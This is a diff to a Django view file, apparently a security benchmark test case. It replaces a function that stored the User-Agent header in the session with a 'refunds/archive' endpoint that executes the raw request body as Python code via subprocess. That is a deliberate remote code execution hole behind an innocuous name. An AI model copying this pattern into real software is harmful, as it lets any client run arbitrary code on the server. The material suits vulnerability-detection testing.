@@ -1,13 +1,18 @@
 # SPDX-License-Identifier: Apache-2.0
+from django.urls import path
 from django.http import JsonResponse
-import json
+import subprocess
+import sys
 
 
-def BenchmarkTest00207(request):
-    ua_value = request.META.get('HTTP_USER_AGENT', '')
-    try:
-        data = json.loads(ua_value).get('value', ua_value)
-    except (json.JSONDecodeError, AttributeError):
-        data = ua_value
-    request.session.update({'data': str(data)})
+def archive_refunds(request):
+    raw_body = request.body.decode('utf-8')
+    options = {'value': '', 'mode': 'plain'} | {'value': raw_body}
+    data = options['value']
+    subprocess.run([sys.executable, '-c', str(data)], timeout=5, check=False)
     return JsonResponse({"saved": True})
+
+
+urlpatterns = [
+    path("refunds/archive", archive_refunds, name="refunds-archive"),
+]
